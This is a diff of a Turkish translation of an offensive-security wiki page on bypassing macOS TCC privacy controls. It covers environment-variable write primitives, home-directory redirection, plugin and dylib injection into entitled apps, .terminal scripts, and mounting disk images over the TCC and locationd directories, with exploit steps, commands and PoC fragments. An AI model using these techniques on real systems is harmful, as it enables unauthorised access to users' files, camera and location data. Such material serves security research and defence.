-4. Süreç dizininizde bir dosya **oluşturuyor veya yeniden adlandırıyorsa**, elinizde bir yazma primitive'i vardır: hedefi bir symlink'e yönlendirin (veya yukarıdaki CVE-2024-44131'de olduğu gibi bir ara dizin üzerinde race gerçekleştirin) ve işlemi `~/Library/Application Support/com.apple.TCC/TCC.db` yoluna yönlendirin.
-
-> [!TIP]
-> Bu yöntemi sınırlayan iki şey var. Birincisi, uygulama [`com.apple.security.cs.allow-dyld-environment-variables`](https://developer.apple.com/documentation/bundleresources/entitlements/com.apple.security.cs.allow-dyld-environment-variables) yetkisiyle dağıtılmadığı sürece, **`DYLD_*` değişkenleri hardened runtime kullanan ikililer tarafından yok sayılır** ("uygulamanın, uygulamanın sürecine kod enjekte etmek için kullanabileceğiniz dynamic linker environment variable'larından etkilenip etkilenemeyeceğini belirten bir Boolean değer") — ayrıca bkz. [Notarization: the hardened runtime](https://eclecticlight.co/2021/01/07/notarization-the-hardened-runtime/). İkincisi, Apple bildirildikçe framework'lere ait debug değişkenlerini tek tek kaldırır; bu nedenle bir macOS sürümünde çalışan bir değişken çoğu zaman sonraki sürümde artık yoktur. Bir değişkeni ayarladıktan sonra uygulama sessizce başlatmayı reddederse, bu değişkenin filtrelenmiş olduğunu varsayın.<sup>[[7]](#references)[[8]](#references)</sup>
-
-Linker değişkenleriyle yapılan eşdeğer numara için [macOS Dyld Hijacking & DYLD_INSERT_LIBRARIES](../../../macos-proces-abuse/macos-library-injection/macos-dyld-hijacking-and-dyld_insert_libraries.md) sayfasına bakın.
-
-### Apple Remote Desktop
-
-Root olarak bu servisi etkinleştirebilirsiniz; **ARD agent'ı tam disk erişimine sahip olur** ve bir kullanıcı bu erişimi kötüye kullanarak yeni bir **TCC kullanıcı veritabanı** kopyalamasını sağlayabilir.
-
-## NFSHomeDirectory ile
-
-TCC, kullanıcıya özgü kaynaklara erişimi denetlemek için kullanıcının HOME klasöründe bir veritabanı kullanır: **$HOME/Library/Application Support/com.apple.TCC/TCC.db**.\
-Bu nedenle, kullanıcı TCC'yi **farklı bir klasörü** gösteren bir $HOME env değişkeniyle yeniden başlatabilirse, **/Library/Application Support/com.apple.TCC/TCC.db** konumunda yeni bir TCC veritabanı oluşturabilir ve TCC'yi herhangi bir uygulamaya herhangi bir TCC izni vermesi için kandırabilir.
+1. FDA veya başka bir cazip TCC izni (`Music`, `TV`, `Terminal`, MDM aracıları...) olan bir hedef seçin ve bağlandığı çerçeveleri listeleyin (`otool -L`, `vmmap`).
+2. Bu çerçevelerde `getenv` dizelerini arayın: `strings -a /System/Library/Frameworks/<X>.framework/<X> | grep -iE '^[A-Z0-9_]{6,}$'`.
+3. Aday değişkenleri `launchctl setenv NAME /path/you/control` aracılığıyla ayarlayın, uygulamayı başlatın ve dosya sisteminde ne yaptığını `fs_usage -w -f filesys <pid>` veya `sudo fs_usage | grep <path>` ile izleyin.
+4. Süreç dizininizde bir dosya **oluşturuyor veya yeniden adlandırıyorsa** , elinizde bir yazma ilkel işlemi vardır: hedefi bir sembolik bağlantıya yönlendirin (ya da yukarıdaki CVE-2024-44131 örneğindeki gibi bir ara dizin üzerinde yarış durumu oluşturun) ve işlemi `~/Library/Application Support/com.apple.TCC/TCC.db` konumuna yönlendirin.
 
 > [!TIP]
-> Apple, **`$HOME`** değerini belirlerken kullanıcının profilinde **`NFSHomeDirectory`** niteliğinde saklanan ayarı kullanır. Bu nedenle, bu değeri değiştirme izni olan bir uygulamayı (**`kTCCServiceSystemPolicySysAdminFiles`**) ele geçirirseniz, bir TCC bypass için bu seçeneği **weaponize** edebilirsiniz.
+> Bunu sınırlayan iki şey var. İlk olarak, **`DYLD_*` değişkenleri, uygulama aşağıdaki yetkilendirmeyle gelmediği sürece güçlendirilmiş çalışma zamanı ikililerinde yok sayılır** [`com.apple.security.cs.allow-dyld-environment-variables`](https://developer.apple.com/documentation/bundleresources/entitlements/com.apple.security.cs.allow-dyld-environment-variables) yetkilendirmesi ("uygulamanın dinamik bağlayıcı ortam değişkenlerinden etkilenip etkilenemeyeceğini belirten bir Boole değeri; bu değişkenleri uygulamanızın sürecine kod eklemek için kullanabilirsiniz") — ayrıca [Notarizasyon: güçlendirilmiş çalışma zamanı](https://eclecticlight.co/2021/01/07/notarization-the-hardened-runtime/) yazısına bakın. İkinci olarak Apple, bildirildikçe çerçevelere özgü hata ayıklama değişkenlerini kaldırır; bu nedenle macOS'un bir sürümünde çalışan bir değişken, sonraki sürümde çoğu zaman artık kullanılamaz. Bir değişkeni ayarladıktan sonra uygulama sessizce başlatmayı reddederse, o değişkenin zaten filtrelendiğini varsayın.<sup>[[7]](#references)[[8]](#references)</sup>
+
+Bağlayıcı değişkenleriyle yapılan eşdeğer numara için [macOS Dyld Hijacking & DYLD_INSERT_LIBRARIES](../../../macos-proces-abuse/macos-library-injection/macos-dyld-hijacking-and-dyld_insert_libraries.md) yazısına bakın.
+
+### <span class="translation-source-anchor" id="apple-remote-desktop"></span>Apple Uzaktan Masaüstü
+
+Root olarak bu hizmeti etkinleştirebilirsiniz; böylece **ARD aracısı tam disk erişimine sahip olur** ve bir kullanıcı bu erişimi kötüye kullanarak yeni bir **TCC kullanıcı veritabanı** kopyalamasını sağlayabilir.
+
+## <span class="translation-source-anchor" id="nfshomedirectory-ile"></span><span class="translation-source-anchor" id="by-nfshomedirectory"></span>**NFSHomeDirectory** aracılığıyla
+
+TCC, kullanıcıya özgü kaynaklara erişimi denetlemek için kullanıcının HOME klasöründe **$HOME/Library/Application Support/com.apple.TCC/TCC.db** konumunda bir veritabanı kullanır.\
+Bu nedenle, kullanıcı, $HOME ortam değişkenini **başka bir klasöre** işaret edecek şekilde ayarlayarak TCC'yi yeniden başlatmayı başarırsa **/Library/Application Support/com.apple.TCC/TCC.db** konumunda yeni bir TCC veritabanı oluşturabilir ve TCC'yi herhangi bir uygulamaya istediği TCC iznini vermesi için kandırabilir.
+
+> [!TIP]
+> Apple'ın, kullanıcının profilinde saklanan **`NFSHomeDirectory`** özniteliğindeki ayarı **`$HOME` değeri** olarak kullandığını unutmayın; dolayısıyla bu değeri değiştirme iznine (**`kTCCServiceSystemPolicySysAdminFiles`**) sahip bir uygulamayı ele geçirirseniz, TCC'yi atlatmak için bu seçeneği **silah olarak kullanabilirsiniz** .
 
 ### [CVE-2020–9934 - TCC](#c19b) <a href="#c19b" id="c19b"></a>
 
-### [CVE-2020-27937 - Directory Utility](#cve-2020-27937-directory-utility-1)
+### <span class="translation-source-anchor" id="cve-2020-27937---directory-utility"></span>[CVE-2020-27937 - Dizin İzlencesi](#cve-2020-27937-directory-utility-1)
 
 ### CVE-2021-30970 - Powerdir
 
-**İlk POC**, kullanıcının **HOME** klasörünü değiştirmek için [**dsexport**](https://www.unix.com/man-page/osx/1/dsexport/) ve [**dsimport**](https://www.unix.com/man-page/osx/1/dsimport/) kullanır.
+**İlk POC** , [**dsexport**](https://www.unix.com/man-page/osx/1/dsexport/) ve kullanıcının **HOME** klasörünü değiştirmek için [**dsimport**](https://www.unix.com/man-page/osx/1/dsimport/) kullanır.
 
 1. Hedef uygulama için bir _csreq_ blob'u alın.
 2. Gerekli erişimi ve _csreq_ blob'unu içeren sahte bir _TCC.db_ dosyası yerleştirin.
-3. Kullanıcının Directory Services girdisini [**dsexport**](https://www.unix.com/man-page/osx/1/dsexport/) ile dışa aktarın.
-4. Kullanıcının home dizinini değiştirmek için Directory Services girdisini düzenleyin.
-5. Düzenlenmiş Directory Services girdisini [**dsimport**](https://www.unix.com/man-page/osx/1/dsimport/) ile içe aktarın.
-6. Kullanıcının _tccd_ sürecini durdurun ve süreci yeniden başlatın.
+3. Kullanıcının Directory Services kaydını [**dsexport**](https://www.unix.com/man-page/osx/1/dsexport/) ile dışa aktarın.
+4. Kullanıcının ev dizinini değiştirmek için Directory Services kaydını düzenleyin.
+5. Düzenlenmiş Directory Services kaydını [**dsimport**](https://www.unix.com/man-page/osx/1/dsimport/) ile içe aktarın.
+6. Kullanıcının _tccd_ sürecini durdurup yeniden başlatın.
 
-İkinci POC, değeri `kTCCServiceSystemPolicySysAdminFiles` olan `com.apple.private.tcc.allow` yetkisine sahip **`/usr/libexec/configd`** dosyasını kullandı.\
-**`configd`** dosyasını **`-t`** seçeneğiyle çalıştırmak mümkündü; böylece saldırgan **yüklenecek özel bir Bundle** belirtebiliyordu. Bu nedenle exploit, kullanıcının home dizinini değiştirmek için kullanılan **`dsexport`** ve **`dsimport`** yönteminin yerine **`configd` code injection** kullanır.
+İkinci POC'de, `com.apple.private.tcc.allow` değeri `kTCCServiceSystemPolicySysAdminFiles` olan **`/usr/libexec/configd`** kullanılıyordu.\
+**`configd`** sürecini **`-t`** seçeneğiyle çalıştırmak mümkündü; saldırgan yüklenecek **özel bir Bundle** belirtebilirdi. Bu nedenle istismar, kullanıcının **yerine geçer** **`dsexport`** ve **`dsimport`** yöntemini **`configd` kod enjeksiyonunu** kullanır.
 
 Daha fazla bilgi için [**orijinal rapora**](https://www.microsoft.com/en-us/security/blog/2022/01/10/new-macos-vulnerability-powerdir-could-lead-to-unauthorized-user-data-access/) bakın.<sup>[[11]](#references)</sup>
 
-## Process injection ile
+## <span class="translation-source-anchor" id="process-injection-ile"></span><span class="translation-source-anchor" id="by-process-injection"></span>Süreç enjeksiyonu aracılığıyla
 
-Bir sürece kod enjekte etmek ve TCC ayrıcalıklarını kötüye kullanmak için farklı teknikler vardır:
+Bir sürecin içine kod enjekte etmek ve TCC ayrıcalıklarını kötüye kullanmak için farklı teknikler vardır:
 
 
 {{#ref}}
 ../../../macos-proces-abuse/
 {{#endref}}
 
-Ayrıca, TCC'yi bypass etmek için bulunan en yaygın process injection yöntemi **plugin'ler (load library)** kullanmaktır.\
-Plugin'ler, genellikle library veya plist biçimindeki ek kodlardır; **ana uygulama tarafından yüklenir** ve onun bağlamında çalıştırılır. Bu nedenle, ana uygulama TCC kısıtlamalı dosyalara erişebiliyorsa (verilen izinler veya entitlement'lar aracılığıyla), **özel kod da bu erişime sahip olur**.
+Ayrıca, TCC'yi atlatmak için en yaygın kullanılan süreç enjeksiyonu, **eklentiler (kitaplık yükleme)** aracılığıyladır.\
+Eklentiler, genellikle kitaplık veya plist biçimindeki ek kodlardır; **ana uygulama tarafından yüklenir** ve onun bağlamında çalışırlar. Bu nedenle, ana uygulamanın TCC tarafından kısıtlanan dosyalara erişimi varsa (verilen izinler veya yetkilendirmeler aracılığıyla), **özel kod da bu erişime sahip olur**.
 
-### CVE-2020-27937 - Directory Utility
+### <span class="translation-source-anchor" id="cve-2020-27937---directory-utility-1"></span>CVE-2020-27937 - Dizin İzlencesi
 
-`/System/Library/CoreServices/Applications/Directory Utility.app` uygulaması **`kTCCServiceSystemPolicySysAdminFiles`** entitlement'ına sahipti, **`.daplug`** uzantılı plugin'ler yüklüyordu ve **hardened runtime kullanmıyordu**.
+Uygulamanın `/System/Library/CoreServices/Applications/Directory Utility.app` **`kTCCServiceSystemPolicySysAdminFiles`** yetkilendirmesi vardı, **`.daplug`** uzantılı eklentiler yüklüyordu ve **güçlendirilmiş çalışma zamanına sahip değildi** .
 
-Bu CVE'yi weaponize etmek için, TCC'yi bypass edip **kullanıcının TCC veritabanını ele geçirmek** üzere (önceki entitlement'ı kötüye kullanarak) **`NFSHomeDirectory`** değiştirilir.
+Bu CVE'yi silahlandırmak için **`NFSHomeDirectory`** , **kullanıcının TCC veritabanını ele geçirmek** ve TCC'yi atlatmak amacıyla (önceki yetkilendirmeden yararlanılarak) **değiştirilir** .
 
-Daha fazla bilgi için [**orijinal rapora**](https://wojciechregula.blog/post/change-home-directory-and-bypass-tcc-aka-cve-2020-27937/) bakın.<sup>[[12]](#references)</sup>
+Daha fazla bilgi için [**orijinal rapora**](https://wojciechregula.blog/post/change-home-directory-and-bypass-tcc-aka-cve-2020-27937/) göz atın.<sup>[[12]](#references)</sup>
 
 ### CVE-2020-29621 - Coreaudiod
 
-**`/usr/sbin/coreaudiod`** ikilisi `com.apple.security.cs.disable-library-validation` ve `com.apple.private.tcc.manager` entitlement'larına sahipti. İlki **code injection'a izin veriyor**, ikincisi ise **TCC'yi yönetme erişimi** sağlıyordu.
+**`/usr/sbin/coreaudiod`** ikili dosyası, `com.apple.security.cs.disable-library-validation` ve `com.apple.private.tcc.manager` yetkilendirmelerine sahipti. İlki **kod enjeksiyonuna izin verirken** , ikincisi ona **TCC'yi yönetme** erişimi sağlıyordu.
 
-Bu ikili, `/Library/Audio/Plug-Ins/HAL` klasöründen **üçüncü taraf plug-in'ler** yükleyebiliyordu. Dolayısıyla, bu POC ile bir **plugin yüklemek ve TCC izinlerini kötüye kullanmak** mümkündü:<sup>[[13]](#references)</sup>
+Bu ikili dosya, `/Library/Audio/Plug-Ins/HAL` klasöründeki **üçüncü taraf eklentilerin** yüklenmesine izin veriyordu. Böylece, aşağıdaki PoC ile **bir eklenti yüklemek ve TCC izinlerini kötüye kullanmak** mümkün oluyordu:<sup>[[13]](#references)</sup>
 
 ```objectivec
 #import <Foundation/Foundation.h>
@@ -325,17 +326,17 @@ __attribute__((constructor)) static void constructor(int argc, const char **argv
 
 Daha fazla bilgi için [**orijinal rapora**](https://wojciechregula.blog/post/play-the-music-and-bypass-tcc-aka-cve-2020-29621/) göz atın.<sup>[[13]](#references)</sup>
 
-### Aygıt Soyutlama Katmanı (DAL) Eklentileri
+### <span class="translation-source-anchor" id="device-abstraction-layer-dal-plug-ins"></span>Aygıt Soyutlama Katmanı (DAL) Eklentileri
 
-Core Media I/O aracılığıyla kamera akışını açan sistem uygulamaları (**`kTCCServiceCamera`** kullanan uygulamalar), `/Library/CoreMediaIO/Plug-Ins/DAL` konumundaki bu eklentileri **işlem içinde yükler** (SIP kısıtlamasına tabi değildir).
+Core Media I/O aracılığıyla kamera akışı açan sistem uygulamaları ( **`kTCCServiceCamera`** yetkisine sahip uygulamalar), SIP tarafından kısıtlanmayan `/Library/CoreMediaIO/Plug-Ins/DAL` konumundaki bu eklentileri **süreç içinde yükler** .
 
-Oraya, yaygın **constructor**'ı içeren bir kitaplık eklemek **code injection** için yeterlidir.
+Buraya yaygın **kurucuya** sahip bir kitaplık koymak, **kod enjekte etmek** için yeterlidir.
 
-Bazı Apple uygulamaları bu zafiyetten etkileniyordu.
+Birkaç Apple uygulaması bu güvenlik açığından etkileniyordu.
 
 ### Firefox
 
-Firefox uygulamasında `com.apple.security.cs.disable-library-validation` ve `com.apple.security.cs.allow-dyld-environment-variables` yetkileri bulunuyordu:<sup>[[14]](#references)</sup>
+Firefox uygulaması `com.apple.security.cs.disable-library-validation` ve `com.apple.security.cs.allow-dyld-environment-variables` yetkilendirmelerine sahipti:<sup>[[14]](#references)</sup>
 
 ```xml
 codesign -d --entitlements :- /Applications/Firefox.app
@@ -363,17 +364,17 @@ Executable=/Applications/Firefox.app/Contents/MacOS/firefox
 </plist>
 ```
 
-Bu konuda kolayca nasıl exploit edileceği hakkında daha fazla bilgi için [**orijinal rapora göz atın**](https://wojciechregula.blog/post/how-to-rob-a-firefox/).<sup>[[14]](#references)</sup>
+Bunu kolayca nasıl istismar edeceğiniz hakkında daha fazla bilgi için [**orijinal rapora göz atın**](https://wojciechregula.blog/post/how-to-rob-a-firefox/).<sup>[[14]](#references)</sup>
 
 ### CVE-2020-10006
 
-`/system/Library/Filesystems/acfs.fs/Contents/bin/xsanctl` binary'si **`com.apple.private.tcc.allow`** ve **`com.apple.security.get-task-allow`** entitlement'larına sahipti. Bu sayede sürece kod enjekte etmek ve TCC ayrıcalıklarını kullanmak mümkündü.
+`/system/Library/Filesystems/acfs.fs/Contents/bin/xsanctl` ikili dosyası **`com.apple.private.tcc.allow`** ve **`com.apple.security.get-task-allow`** yetkilendirmelerine sahipti; bu da süreç içine kod enjekte edilmesine ve TCC ayrıcalıklarının kullanılmasına olanak tanıyordu.
 
 ### CVE-2023-26818 - Telegram
 
-Telegram, **`com.apple.security.cs.allow-dyld-environment-variables`** ve **`com.apple.security.cs.disable-library-validation`** entitlement'larına sahipti. Bu nedenle, kamera kaydı gibi **izinlerine erişmek** için uygulamayı kötüye kullanmak mümkündü. [**Payload'ı yazıda bulabilirsiniz**](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/).<sup>[[15]](#references)</sup>
+Telegram, **`com.apple.security.cs.allow-dyld-environment-variables`** ve **`com.apple.security.cs.disable-library-validation`** yetkilendirmelerine sahipti; dolayısıyla bunları kötüye kullanarak kamera kaydı gibi **izinlerine erişmek** mümkündü. Bulabilirsiniz: [**yazıda yükü**](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/).<sup>[[15]](#references)</sup>
 
-Bir kütüphaneyi yüklemek için env variable'ın nasıl kullanıldığına dikkat edin: bu kütüphaneyi enjekte etmek amacıyla **özel bir plist** oluşturuldu ve kütüphaneyi başlatmak için **`launchctl`** kullanıldı:<sup>[[15]](#references)</sup>
+Kitaplığı yüklemek için env değişkeninin nasıl kullanılacağına dikkat edin. Bu kitaplığı içeri aktarmak üzere özel bir **plist** oluşturuldu ve başlatmak için **`launchctl`** kullanıldı:<sup>[[15]](#references)</sup>
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -405,15 +406,15 @@ Bir kütüphaneyi yüklemek için env variable'ın nasıl kullanıldığına dik
 launchctl load com.telegram.launcher.plist
 ```
 
-## Açık çağrılarla
+## <span class="translation-source-anchor" id="açık-çağrılarla"></span><span class="translation-source-anchor" id="by-open-invocations"></span>open çağrılarıyla
 
-Sandbox içindeyken bile **`open`** çağrılabilir
+Korumalı alan içindeyken bile **`open`** komutunu çağırmak mümkündür.
 
-### Terminal Script'leri
+### <span class="translation-source-anchor" id="terminal-scriptleri"></span><span class="translation-source-anchor" id="terminal-scripts"></span>Terminal betikleri
 
-Terminal'e **Full Disk Access (FDA)** vermek, özellikle teknolojiyle ilgilenen kişilerin kullandığı bilgisayarlarda oldukça yaygındır. Ayrıca **`.terminal`** script'lerini bu yetkiyle çağırmak da mümkündür.
+Özellikle teknoloji alanında çalışanların kullandığı bilgisayarlarda terminale **Tam Disk Erişimi (FDA)** vermek oldukça yaygındır. Ayrıca bu erişimle **`.terminal`** betiklerini çalıştırmak mümkündür.
 
-**`.terminal`** script'leri, yürütülecek komutun **`CommandString`** anahtarında bulunduğu şu örnekteki gibi plist dosyalarıdır:
+**`.terminal`** betikleri, yürütülecek komutun **`CommandString`** anahtarında belirtildiği aşağıdaki gibi plist dosyalarıdır:
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -433,7 +434,7 @@ Terminal'e **Full Disk Access (FDA)** vermek, özellikle teknolojiyle ilgilenen 
 </plist>
 ```
 
-Bir uygulama, /tmp gibi bir konuma bir terminal betiği yazabilir ve bunu şu tür bir komutla başlatabilir:
+Bir uygulama /tmp gibi bir konuma terminal betiği yazıp şu tür bir komutla çalıştırabilir:
 
 ```objectivec
 // Write plist in /tmp/tcc.terminal
@@ -446,12 +447,12 @@ exploit_location]; task.standardOutput = pipe;
 [task launch];
 ```
 
-## Mount ederek
+## <span class="translation-source-anchor" id="mount-ederek"></span><span class="translation-source-anchor" id="by-mounting"></span>Bağlama yoluyla
 
-### CVE-2020-9771 - mount_apfs TCC bypass ve yetki yükseltme
+### <span class="translation-source-anchor" id="cve-2020-9771---mount_apfs-tcc-bypass-ve-yetki-yükseltme"></span><span class="translation-source-anchor" id="cve-2020-9771---mount_apfs-tcc-bypass-and-privilege-escalation"></span>CVE-2020-9771 - mount_apfs TCC atlatma ve ayrıcalık yükseltme
 
-**Herhangi bir kullanıcı** (yetkisiz kullanıcılar bile) bir Time Machine snapshot'ı oluşturup bağlayabilir ve bu snapshot'taki **TÜM dosyalara erişebilir**.\
-Gerekli **tek ayrıcalık**, kullanılan uygulamanın (`Terminal` gibi) bir yönetici tarafından verilmesi gereken **Full Disk Access** (FDA) erişimine (`kTCCServiceSystemPolicyAllfiles`) sahip olmasıdır.<sup>[[2]](#references)</sup>
+**Herhangi bir kullanıcı** (ayrıcalıksız olanlar bile) bir Time Machine anlık görüntüsü oluşturup bağlayabilir ve bu anlık görüntüdeki **TÜM dosyalara erişebilir** .\
+Gerekli **tek ayrıcalık** , kullanılan uygulamanın (ör. `Terminal`) yönetici tarafından verilmesi gereken **Tam Disk Erişimi** (FDA) erişimine (`kTCCServiceSystemPolicyAllfiles`) sahip olmasıdır.<sup>[[2]](#references)</sup>
 
 ```bash
 # Create snapshot
@@ -473,11 +474,11 @@ mkdir /tmp/snap
 ls /tmp/snap/Users/admin_user # This will work
 ```
 
-Daha ayrıntılı bir açıklama [**orijinal raporda bulunabilir**](https://theevilbit.github.io/posts/cve_2020_9771/)**.**<sup>[[20]](#references)</sup>
+Daha ayrıntılı bir açıklamaya [**özgün raporda**](https://theevilbit.github.io/posts/cve_2020_9771/). ulaşabilirsiniz.<sup>[[20]](#references)</sup>
 
-### CVE-2021-1784 & CVE-2021-30808 - TCC dosyasının üzerine mount etme
+### <span class="translation-source-anchor" id="cve-2021-1784--cve-2021-30808---tcc-dosyasının-üzerine-mount-etme"></span><span class="translation-source-anchor" id="cve-2021-1784--cve-2021-30808---mount-over-tcc-file"></span>CVE-2021-1784 ve CVE-2021-30808 - TCC dosyasının üzerine bağlama
 
-TCC DB dosyası korumalı olsa bile, dizinin üzerine yeni bir TCC.db dosyası **mount etmek** mümkündü:
+TCC DB dosyası korumalı olsa bile, dizine yeni bir TCC.db dosyası **bağlamak** mümkündü:
 
 ```bash
 # CVE-2021-1784
@@ -500,56 +501,56 @@ def create_dmg():
     os.system("hdiutil detach /tmp/mnt 1>/dev/null")
 ```
 
-[**Orijinal yazımdaki**](https://theevilbit.github.io/posts/cve-2021-30808/) **full exploit**'i inceleyin.<sup>[[21]](#references)</sup>
+[**Özgün yazıdaki**](https://theevilbit.github.io/posts/cve-2021-30808/) **istismarın tamamına** göz atın.<sup>[[21]](#references)</sup>
 
 ### CVE-2024-40855
 
-[Orijinal yazıda](https://www.kandji.io/blog/macos-audit-story-part2) açıklandığı gibi, bu CVE `diskarbitrationd`'yi istismar ediyordu.<sup>[[16]](#references)</sup>
+[Özgün yazıda](https://www.kandji.io/blog/macos-audit-story-part2) açıklandığı gibi, bu CVE `diskarbitrationd` hizmetindeki bir açıktan yararlandı.<sup>[[16]](#references)</sup>
 
-Public `DiskArbitration` framework'ündeki `DADiskMountWithArgumentsCommon` fonksiyonu güvenlik kontrollerini gerçekleştiriyordu. Ancak, `diskarbitrationd`'yi doğrudan çağırarak bu kontrolleri atlatmak ve böylece yolda `../` öğeleri ile symlink'ler kullanmak mümkündü.
+Herkese açık `DiskArbitration` çerçevesindeki `DADiskMountWithArgumentsCommon` işlevi güvenlik denetimlerini gerçekleştiriyordu. Ancak `diskarbitrationd` doğrudan çağrılarak bu denetimi atlatmak ve böylece yolda `../` öğeleriyle sembolik bağlantıları kullanmak mümkündür.
 
-Bu, `diskarbitrationd`'nin `com.apple.private.security.storage-exempt.heritable` entitlement'ı sayesinde bir saldırganın TCC veritabanının üzerine yazmak da dahil olmak üzere herhangi bir konuma mount işlemi yapmasına olanak tanıyordu.
+Bu, saldırganın `diskarbitrationd` hizmetinin `com.apple.private.security.storage-exempt.heritable` yetkisi sayesinde TCC veritabanının üzerine bağlama da dahil olmak üzere herhangi bir konuma istediği içeriği bağlamasına olanak tanıdı.
 
 ### asr
 
-**`/usr/sbin/asr`** aracı, tüm diski kopyalayıp TCC korumalarını atlayarak başka bir konuma mount etmeye olanak tanıyordu.
+**`/usr/sbin/asr`** aracı, tüm diski kopyalayıp başka bir konuma bağlayarak TCC korumalarını atlatmaya olanak tanıyordu.
 
-### CVE-2022-22655 - Konum Servisleri
+### <span class="translation-source-anchor" id="cve-2022-22655---location-services"></span>CVE-2022-22655 - Konum Servisleri
 
-Konum Servisleri, diğer servisler gibi bir TCC veritabanında **saklanmaz**. Bunları, kendi izin listesini **`/var/db/locationd/clients.plist`** dosyasında tutan `locationd` yönetir:<sup>[[4]](#references)</sup>
+Konum Servisleri, diğer servisler gibi bir TCC veritabanında **saklanmaz** . Bunları, kendi izin listesini **`/var/db/locationd/clients.plist`** dosyasında tutan `locationd` yönetir:<sup>[[4]](#references)</sup>
 
 ```bash
 # Requires FDA to read
 sudo plutil -p /var/db/locationd/clients.plist | head -40
 ```
 
-Her kayıt istemciye (bundle ID veya executable path) göre anahtarlanır ve `Authorized`, `BundleId`, `Executable` ve `Registered` gibi alanlar içerir.<sup>[[4]](#references)</sup>
+Her girdi, istemciye (paket kimliği veya yürütülebilir dosyanın yolu) göre anahtarlanır ve `Authorized`, `BundleId`, `Executable` ve `Registered` gibi alanlar içerir.<sup>[[4]](#references)</sup>
 
-`clients.plist` dosyasının kendisi Sandbox/TCC tarafından korunur ve root olarak bile düzenlenemez — ancak **`/var/db/locationd/` dizini mount işlemine karşı korunmuyordu**. Bu nedenle root olarak çalışan bir saldırgan, kendi `clients.plist` dosyasını (binary'si `Authorized` olarak işaretlenmiş şekilde) içeren bir disk image oluşturup bunu dizinin üzerine mount edebilir ve sahte izin listesinin devreye girmesi için `locationd`'yi yeniden başlatabilirdi.<sup>[[3]](#references)</sup>
+`clients.plist` dosyasının kendisi Sandbox/TCC tarafından korunur ve root olarak bile düzenlenemez — ancak **`/var/db/locationd/` dizini bağlanmaya karşı korunmuyordu**. Böylece root olarak çalışan bir saldırgan, kendi `clients.plist` dosyasını içeren (ikili dosyasının `Authorized` olarak işaretlendiği) bir disk görüntüsü oluşturabilir, bunu dizine bağlayabilir ve sahte izin listesinin etkinleşmesi için `locationd` hizmetini yeniden başlatabilirdi.<sup>[[3]](#references)</sup>
 
 > [!TIP]
-> Bu, yukarıdaki `hdiutil`/`mount` TCC bypass'larıyla aynı yöntemdir: *dosya* korunur, içinde bulunduğu *dizin* korunmaz; bu yüzden dosyayı değil, dizinin tamamını değiştirirsiniz.
+> Bu, yukarıdaki `hdiutil`/`mount` TCC atlatma yöntemleriyle aynı örüntüdür: *dosya* korunur, ancak dosyanın bulunduğu *dizin* korunmaz; dolayısıyla dosyayı değil, dizinin tamamını değiştirirsiniz.
 
-## Başlangıç uygulamalarıyla
+## <span class="translation-source-anchor" id="başlangıç-uygulamalarıyla"></span><span class="translation-source-anchor" id="by-startup-apps"></span>Başlangıç uygulamaları üzerinden
 
 
 {{#ref}}
 ../../../../macos-auto-start-locations.md
 {{#endref}}
 
-## grep ile
+## <span class="translation-source-anchor" id="grep-ile"></span><span class="translation-source-anchor" id="by-grep"></span>grep üzerinden
 
-Bazı durumlarda dosyalar e-posta adresleri, telefon numaraları, mesajlar gibi hassas bilgileri korumasız konumlarda saklar (Apple'a göre bu bir güvenlik açığı sayılır).
+Bazı durumlarda dosyalar; e-posta adresleri, telefon numaraları, mesajlar gibi hassas bilgileri korumasız konumlarda saklar (Apple bunu güvenlik açığı olarak değerlendirir).
 
 <figure><img src="../../../../../images/image (474).png" alt=""><figcaption></figcaption></figure>
 
-## Synthetic Clicks
+## <span class="translation-source-anchor" id="synthetic-clicks"></span>Yapay Tıklamalar
 
 Bu artık çalışmıyor, ancak [**geçmişte çalışıyordu**](https://twitter.com/noarfromspace/status/639125916233416704/photo/1)**:**
 
 <figure><img src="../../../../../images/image (29).png" alt=""><figcaption></figcaption></figure>
 
-[**CoreGraphics events**](https://objectivebythesea.org/v2/talks/OBTS_v2_Wardle.pdf) kullanan başka bir yöntem:<sup>[[17]](#references)</sup>
+[**CoreGraphics olaylarını**](https://objectivebythesea.org/v2/talks/OBTS_v2_Wardle.pdf) kullanmanın başka bir yolu:<sup>[[17]](#references)</sup>
 
 <figure><img src="../../../../../images/image (30).png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -557,28 +558,28 @@ Bu artık çalışmıyor, ancak [**geçmişte çalışıyordu**](https://twitter
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
-- [1] [CVE-2020–9934: macOS Transparency, Consent, and Control (TCC) Framework'ünü Bypass Etme](https://medium.com/@mattshockl/cve-2020-9934-bypassing-the-os-x-transparency-consent-and-control-tcc-framework-for-4e14806f1de8)
-- [2] [macOS TCC Kullanıcı Gizliliği Korumalarını Yanlışlıkla ve Tasarım Gereği Bypass Etme](https://www.sentinelone.com/labs/bypassing-macos-tcc-user-privacy-protections-by-accident-and-design/)
-- [3] [CVE-2022-22655 - TCC Location Services bypass (orijinal rapor)](https://theevilbit.github.io/posts/cve-2022-22655/)
-- [4] [Carmen Sandiego Dünyanın Neresinde: macOS'ta Location Services'i Kötüye Kullanma](https://slyd0g.medium.com/where-in-the-world-is-carmen-sandiego-abusing-location-services-on-macos-10e9f4eefb71)
-- [5] [Jamf Threat Labs - CVE-2024-44131: TCC bypass, iCloud'dan veri çalıyor](https://www.jamf.com/blog/tcc-bypass-steals-data-from-icloud/)
+- [1] [CVE-2020–9934: macOS Transparency, Consent, and Control (TCC) çerçevesini atlatma](https://medium.com/@mattshockl/cve-2020-9934-bypassing-the-os-x-transparency-consent-and-control-tcc-framework-for-4e14806f1de8)
+- [2] [macOS TCC Kullanıcı Gizliliği Korumalarını Yanlışlıkla ve Tasarımla Atlatma](https://www.sentinelone.com/labs/bypassing-macos-tcc-user-privacy-protections-by-accident-and-design/)
+- [3] [CVE-2022-22655 - TCC Konum Servislerini atlatma (özgün rapor)](https://theevilbit.github.io/posts/cve-2022-22655/)
+- [4] [Carmen Sandiego Dünyanın Neresinde: macOS'ta Konum Servislerini Kötüye Kullanma](https://slyd0g.medium.com/where-in-the-world-is-carmen-sandiego-abusing-location-services-on-macos-10e9f4eefb71)
